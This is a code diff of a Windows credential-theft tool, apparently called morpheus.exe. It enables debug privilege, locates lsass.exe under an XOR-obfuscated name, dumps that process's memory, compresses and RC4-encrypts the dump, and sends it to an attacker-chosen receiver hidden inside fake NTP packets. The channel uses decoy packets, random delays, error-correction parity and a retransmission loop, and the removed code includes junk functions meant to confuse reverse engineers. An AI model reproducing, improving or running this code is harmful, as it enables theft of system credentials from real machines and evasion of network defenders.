-        // timestamp
-        unsigned int ts=(unsigned int)(time(NULL)+2208988800UL+(rand()%20));
-        for(int i=0;i<4;i++) payload[i]=(ts>>(24-8*i))&0xFF;
-
-        // extract fragment
-        unsigned char buf[FRAGMENT_SIZE];
-        int off=seq*FRAGMENT_SIZE;
-        int rem=MIN((int)compressedSize-off,FRAGMENT_SIZE);
-        memset(buf,0,FRAGMENT_SIZE);
-        if(rem>0) memcpy(buf,compressedData+off,rem);
-
-        // pack into 4B
-        uint32_t plain=0;
-        for(int b=0;b<FRAGMENT_SIZE;b++)
-            plain|=((uint32_t)buf[b])<<(8*(FRAGMENT_SIZE-1-b));
-        unsigned char plain_bytes[4]={
-            (plain>>24)&0xFF,(plain>>16)&0xFF,
-            (plain>>8)&0xFF,plain&0xFF
-        };
-
-        // encrypt
-        unsigned char cipher[4];
-        rc4_crypt(S_data,plain_bytes,cipher,4);
-        memcpy(payload+4,cipher,4);
-
-        // send
-        SendNTPPacket(target_ip,target_port,payload);
-
-        // random decoy
-        if(rand()%5==0) SendDecoyNTPPacket(target_ip,target_port);
-
-        // short sleep
-        Sleep((rand()%(BASE_DELAY_MAX-BASE_DELAY_MIN+1))+BASE_DELAY_MIN);
+    // --- send data fragments ---
+    for (int k = 0; k < totalFrags; k++) {
+        int seq = order[k];
+        int off = seq * FRAGMENT_DATA_SIZE;
+        int rem = MIN((int)dataSize - off, FRAGMENT_DATA_SIZE);
+        SendDataFragment(ip, port, (uint32_t)seq,
+                         (const uint8_t*)data + off, rem > 0 ? rem : 0);
+        Sleep((rand() % (BASE_DELAY_MAX - BASE_DELAY_MIN + 1)) + BASE_DELAY_MIN);
     }
-    free(indices);
+    free(order);
 
-    // -- send FEC shards
-    int block_start=0,block_index=0;
-    while(block_start<total_fragments){
-        int k_block=MIN(BLOCK_SIZE,total_fragments-block_start);
-        unsigned char parity0[BLOCK_SIZE]={0},parity1[BLOCK_SIZE]={0},data_blk[BLOCK_SIZE];
+    // --- send FEC parity blocks ---
+    int blockStart = 0;
+    uint32_t blockIdx = 0;
+    while (blockStart < totalFrags) {
+        int k_block = MIN(BLOCK_K, totalFrags - blockStart);
 
-        // pos0
-        for(int i=0;i<k_block;i++){
-            int idx=block_start+i,off=idx*FRAGMENT_SIZE;
-            data_blk[i]=(off<(int)compressedSize)?(unsigned char)compressedData[off]:0;
-        }
-        rs_encode_block(data_blk,k_block,parity0,k_block);
-
-        // pos1
-        for(int i=0;i<k_block;i++){
-            int idx=block_start+i,off=idx*FRAGMENT_SIZE+1;
-            data_blk[i]=(off<(int)compressedSize)?(unsigned char)compressedData[off]:0;
-        }
-        rs_encode_block(data_blk,k_block,parity1,k_block);
-
-        // send shards
-        for(int j=0;j<k_block;j++){
-            unsigned char payload[8];
-            unsigned int ts=(unsigned int)(time(NULL)+2208988800UL+(rand()%20));
-            for(int i=0;i<4;i++) payload[i]=(ts>>(24-8*i))&0xFF;
-
-            uint32_t fec_seq=0x80000000u|((block_index*BLOCK_SIZE+j)&0x7FFFFFFF);
-            uint32_t plain=((fec_seq&0xFFFF)<<16)|((parity0[j]<<8)|parity1[j]);
-            unsigned char plain_bytes[4]={
-                (plain>>24)&0xFF,(plain>>16)&0xFF,
-                (plain>>8)&0xFF,plain&0xFF
-            };
-
-            unsigned char cipher[4];
-            rc4_crypt(S_fec,plain_bytes,cipher,4);
-            memcpy(payload+4,cipher,4);
-
-            SendNTPPacket(target_ip,target_port,payload);
-            Sleep((rand()%(BASE_DELAY_MAX-BASE_DELAY_MIN+1))+BASE_DELAY_MIN);
+        // gather fragments for this block
+        uint8_t fragBuf[BLOCK_K][FRAGMENT_DATA_SIZE];
+        memset(fragBuf, 0, sizeof(fragBuf));
+        for (int i = 0; i < k_block; i++) {
+            int off = (blockStart + i) * FRAGMENT_DATA_SIZE;
+            int rem = MIN((int)dataSize - off, FRAGMENT_DATA_SIZE);
+            if (rem > 0) memcpy(fragBuf[i], data + off, rem);
         }
 
-        block_index++;
-        block_start+=k_block;
+        // encode parity
+        uint8_t parBuf[BLOCK_M][FRAGMENT_DATA_SIZE];
+        memset(parBuf, 0, sizeof(parBuf));
+        rs_encode_block(fragBuf, k_block, parBuf, BLOCK_M);
+
+        // send parity fragments
+        for (int j = 0; j < BLOCK_M; j++) {
+            SendFECFragment(ip, port, blockIdx, (uint32_t)j, parBuf[j]);
+            Sleep((rand() % (BASE_DELAY_MAX - BASE_DELAY_MIN + 1)) + BASE_DELAY_MIN);
+        }
+
+        blockIdx++;
+        blockStart += k_block;
     }
 
-    printf("[+] All data and FEC packets sent.\n");
-    return total_fragments;
+    printf("[+] All data + FEC sent.\n");
+    return totalFrags;
 }
 
-//
-// ================================
-//   RETRANSMISSION FEEDBACK LOOP
-// ================================
-//
-// Receive a compact feedback packet listing missing IDs, retransmit them.
-//
-void ProcessRetransmissions(const char *target_ip,int target_port,const char *compressedData,size_t compressedSize,int total_fragments){
-    int attempt=0,missingCount=0;
-    do{
-        SOCKET fb=socket(AF_INET,SOCK_DGRAM,IPPROTO_UDP);
-        int buf=SOCKET_RCVBUF_SIZE;
-        setsockopt(fb,SOL_SOCKET,SO_RCVBUF,(const char*)&buf,sizeof(buf));
+// =======================
+//   RETRANSMISSION
+// =======================
+static void ProcessRetransmissions(const char *ip, int port,
+                                   const char *data, size_t dataSize, int totalFrags) {
+    for (int attempt = 0; attempt < MAX_RETRANS; attempt++) {
+        // listen for feedback on FEEDBACK_PORT
+        SOCKET fb = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+        struct sockaddr_in local = {0};
+        local.sin_family = AF_INET;
+        local.sin_port = htons(FEEDBACK_PORT);
+        local.sin_addr.s_addr = INADDR_ANY;
+        bind(fb, (struct sockaddr*)&local, sizeof(local));
 
-        struct sockaddr_in local={0},sender;
-        local.sin_family=AF_INET; local.sin_port=htons(123);
-        local.sin_addr.s_addr=INADDR_ANY;
-        bind(fb,(struct sockaddr*)&local,sizeof(local));
+        int tout = FEEDBACK_TIMEOUT;
+        setsockopt(fb, SOL_SOCKET, SO_RCVTIMEO, (const char*)&tout, sizeof(tout));
 
-        int tout=FEEDBACK_TIMEOUT;
-        setsockopt(fb,SOL_SOCKET,SO_RCVTIMEO,(const char*)&tout,sizeof(tout));
-
-        char fbBuf[1024];
-        int slen=sizeof(sender);
-        int len=recvfrom(fb,fbBuf,sizeof(fbBuf),0,(struct sockaddr*)&sender,&slen);
+        char buf[65536]; // support up to ~16K missing fragments
+        struct sockaddr_in sender;
+        int slen = sizeof(sender);
+        int len = recvfrom(fb, buf, sizeof(buf), 0, (struct sockaddr*)&sender, &slen);
         closesocket(fb);
 
-        if(len>4){
-            missingCount=(fbBuf[0]<<24)|(fbBuf[1]<<16)|(fbBuf[2]<<8)|fbBuf[3];
-            if(missingCount<=0) break;
-            printf("[*] Feedback: %d missing fragments. Retransmitting...\n",missingCount);
-            for(int i=0;i<missingCount;i++){
-                int off=4+i*4;
-                int seq=(fbBuf[off]<<24)|(fbBuf[off+1]<<16)|(fbBuf[off+2]<<8)|fbBuf[off+3];
-                unsigned char payload[8];
-                unsigned int ts=(unsigned int)(time(NULL)+2208988800UL+(rand()%20));
-                for(int b=0;b<4;b++) payload[b]=(ts>>(24-8*b))&0xFF;
-                unsigned char buf2[FRAGMENT_SIZE]={0};
-                int data_off=seq*FRAGMENT_SIZE;
-                int rem=MIN((int)compressedSize-data_off,FRAGMENT_SIZE);
-                if(rem>0) memcpy(buf2,compressedData+data_off,rem);
-                uint32_t plain=0;
-                for(int b=0;b<FRAGMENT_SIZE;b++)
-                    plain|=((uint32_t)buf2[b])<<(8*(FRAGMENT_SIZE-1-b));
-                unsigned char plain_bytes[4]={
-                    (plain>>24)&0xFF,(plain>>16)&0xFF,
-                    (plain>>8)&0xFF,plain&0xFF
-                };
-                unsigned char cipher[4];
-                rc4_crypt(S_data,plain_bytes,cipher,4);
-                memcpy(payload+4,cipher,4);
-                SendNTPPacket(target_ip,target_port,payload);
-                printf("[+] Retransmitted fragment %d\n",seq);
-                Sleep((rand()%(BASE_DELAY_MAX-BASE_DELAY_MIN+1))+BASE_DELAY_MIN);
-            }
-        } else {
-            missingCount=0;
-        }
-        attempt++;
-    } while(missingCount>0 && attempt<MAX_RETRANS);
+        if (len < 4) break;
 
-    if(missingCount>0) printf("[!] %d fragments still missing.\n",missingCount);
-    else printf("[+] All missing fragments retransmitted.\n");
+        uint32_t missingCount = ((uint8_t)buf[0] << 24) | ((uint8_t)buf[1] << 16) |
+                                ((uint8_t)buf[2] << 8)  |  (uint8_t)buf[3];
+        if (missingCount == 0) break;
+        if ((int)len < 4 + (int)missingCount * 4) break;
+
+        printf("[*] Feedback: %u missing. Retransmitting...\n", missingCount);
+        for (uint32_t i = 0; i < missingCount; i++) {
+            int off = 4 + i * 4;
+            uint32_t seq = ((uint8_t)buf[off] << 24) | ((uint8_t)buf[off+1] << 16) |
+                           ((uint8_t)buf[off+2] << 8) | (uint8_t)buf[off+3];
+            int doff = seq * FRAGMENT_DATA_SIZE;
+            int rem = MIN((int)dataSize - doff, FRAGMENT_DATA_SIZE);
+            SendDataFragment(ip, port, seq,
+                             (const uint8_t*)data + doff, rem > 0 ? rem : 0);
+            Sleep((rand() % (BASE_DELAY_MAX - BASE_DELAY_MIN + 1)) + BASE_DELAY_MIN);
+        }
+        printf("[+] Retransmitted %u fragments.\n", missingCount);
+    }
 }
 
-//
 // =======================
-//   MAIN ENTRYPOINT
+//   KEY PARSING
 // =======================
-//
-// Orchestrate privilege, dump, compress, exfiltrate, retransmit.
-//
-int main(void){
-    srand((unsigned int)time(NULL));
+// Parse a 64-char hex string into 32 bytes
+static BOOL ParseHexKey(const char *hex, uint8_t key[32]) {
+    if (strlen(hex) != 64) return FALSE;
+    for (int i = 0; i < 32; i++) {
+        unsigned int b;
+        if (sscanf(hex + i * 2, "%02x", &b) != 1) return FALSE;
+        key[i] = (uint8_t)b;
+    }
+    return TRUE;
+}
 
-    // build GF tables
+// =======================
+//   MAIN
+// =======================
+int main(int argc, char **argv) {
+    srand((unsigned int)time(NULL) ^ GetCurrentProcessId());
     init_gf();
 
-    // enable debug privilege
-    if(!EnableDebugPrivilege()){
-        printf("[!] Unable to enable SeDebugPrivilege.\n");
+    if (!EnableDebugPrivilege()) {
+        printf("[!] SeDebugPrivilege failed.\n");
         return 1;
     }
 
-    // init networking & crypto
     InitNtpSocket();
-    InitEncryptionContexts();
 
-    // decode obfuscated "lsass.exe"
-    wchar_t encodedTarget[]={ 'l'^0x13,'s'^0x13,'a'^0x13,'s'^0x13,'s'^0x13,'.'^0x13,'e'^0x13,'x'^0x13,'e'^0x13,L'\0'};
-    wchar_t targetName[256];
-    DecodeString(encodedTarget,0x13,targetName,256);
-    wprintf(L"[*] Target process: %s\n",targetName);
+    // --- parse arguments ---
+    char target_ip[64] = {0};
+    int target_port = 123;
+    char keyHex[128] = {0};
 
-    // get receiver
-    char target_ip[64]; int target_port;
-    printf("[*] Receiver IP: ");
-    if(scanf("%63s",target_ip)!=1) return 1;
-    printf("[*] Receiver port: ");
-    if(scanf("%d",&target_port)!=1) return 1;
+    if (argc >= 4) {
+        strncpy(target_ip, argv[1], 63);
+        target_port = atoi(argv[2]);
+        strncpy(keyHex, argv[3], 127);
+    } else {
+        printf("Usage: morpheus.exe <receiver_ip> <receiver_port> <64-char-hex-key>\n");
+        printf("  Generate key: openssl rand -hex 32\n");
+        return 1;
+    }
 
-    // find PID
-    DWORD pid=GetTargetProcessPID(targetName);
-    if(!pid){printf("[!] Process not found.\n");return 1;}
-    wprintf(L"[+] Found PID %lu\n",pid);
+    if (!ParseHexKey(keyHex, g_key)) {
+        printf("[!] Invalid key. Provide 64 hex chars (256-bit).\n");
+        return 1;
+    }
 
-    // dump memory
-    char *dumpBuf=NULL; size_t dumpSz=0;
-    if(!DumpProcessToMemory(pid,&dumpBuf,&dumpSz)){
-        printf("[!] Dump failed.\n"); return 1;}
-    printf("[+] Dumped %zu bytes\n",dumpSz);
+    // --- find target ---
+    wchar_t enc[] = { 'l'^0x13,'s'^0x13,'a'^0x13,'s'^0x13,'s'^0x13,
+                      '.'^0x13,'e'^0x13,'x'^0x13,'e'^0x13, L'\0' };
+    wchar_t target[256];
+    DecodeString(enc, 0x13, target, 256);
 
-    // compress
-    char *compBuf=NULL; size_t compSz=0;
-    int cres=CompressBuffer(dumpBuf,dumpSz,&compBuf,&compSz);
+    DWORD pid = GetTargetProcessPID(target);
+    if (!pid) { printf("[!] Target not found.\n"); return 1; }
+    printf("[+] PID %lu\n", pid);
+
+    // --- dump ---
+    char *dumpBuf = NULL; size_t dumpSz = 0;
+    if (!DumpProcessToMemory(pid, &dumpBuf, &dumpSz)) {
+        printf("[!] Dump failed.\n"); return 1;
+    }
+    printf("[+] Dumped %zu bytes.\n", dumpSz);
+
+    // --- compress ---
+    char *compBuf = NULL; size_t compSz = 0;
+    if (CompressBuffer(dumpBuf, dumpSz, &compBuf, &compSz) != Z_OK) {
+        printf("[!] Compression failed.\n"); free(dumpBuf); return 1;
+    }
     free(dumpBuf);
-    if(cres!=Z_OK){printf("[!] Compress error %d\n",cres);return 1;}
-    printf("[+] Compressed to %zu bytes\n",compSz);
+    printf("[+] Compressed to %zu bytes.\n", compSz);
 
-    // exfiltrate
-    int total=SendCompressedDumpAsNTP(target_ip,target_port,compBuf,compSz);
-    if(total<0){printf("[!] Send error\n");free(compBuf);return 1;}
-    printf("[+] Sent %d fragments\n",total);
+    // --- exfiltrate ---
+    int total = SendCompressedDump(target_ip, target_port, compBuf, compSz);
+    if (total < 0) { free(compBuf); return 1; }
 
-    // retransmit missing
-    ProcessRetransmissions(target_ip,target_port,compBuf,compSz,total);
+    // --- retransmit ---
+    ProcessRetransmissions(target_ip, target_port, compBuf, compSz, total);
 
     free(compBuf);
+    closesocket(ntp_sock);
+    WSACleanup();
     printf("[+] Done.\n");
     return 0;
 }
-
-//
-// =======================
-//   DUMMY/NOP FUNCTIONS
-// =======================
-//
-// Bloat & confuse reverse engineers.
-//
-static void NoOp1(void){ __asm__ __volatile__("nop"); }
-static void NoOp2(void){ }
-int PhantomLogic(int p,int q){int r=p*q; if(r<0)r=-r; return (r^0xABCDEF)&0xFF;}
-char* DummyBufferAlloc(void){return (char*)malloc(128);}
-void DummyBufferFree(char*p){free(p);}
-int Compute42(int a){return (a*42)^0x1234;}
-void JunkFunction1(void){volatile int x=0; for(int i=0;i<100;i++) x+=i;}
-double UselessCalc(double x){double y=x*3.14159; return y-(int)y;}
-void FillDummy(char*buf,size_t n){ for(size_t i=0;i<n;i++) buf[i]=(char)(i&0xFF); }
-
-#ifdef __cplusplus
-class Empty{public:Empty(){} void doNothing() const{} ~Empty(){}};
-class Confuser{int v;public:Confuser():v(0){} void confuse(){v^=0xDEAD;} int get()const{return v;} ~Confuser(){}};
-class Obscure{double d;public:Obscure(double d_=0):d(d_){} double get()const{return d;} void set(double d_){d=d_;} ~Obscure(){}};
-class Noise{char b[32];public:Noise(){memset(b,0,32);} void randomize(){for(int i=0;i<32;i++)b[i]=rand()&0xFF;} ~Noise(){}};
-#endif
-
-static int UnusedTable[16]={
-    0xDEADBEEF,0xCAFEBABE,0x8BADF00D,0xFEEDFACE,
-    0xBAADF00D,0x0D15EA5E,0xFACEFEED,0x12345678,
-    0x87654321,0x0BADCAFE,0xF00DBABE,0xB16B00B5,
-    0x0DEFACED,0xC001D00D,0xDEFEC8ED,0xBA5EBA11
-};
-static void UseUnusedTable(void){ for(int i=0;i<16;i++) UnusedTable[i]++; }
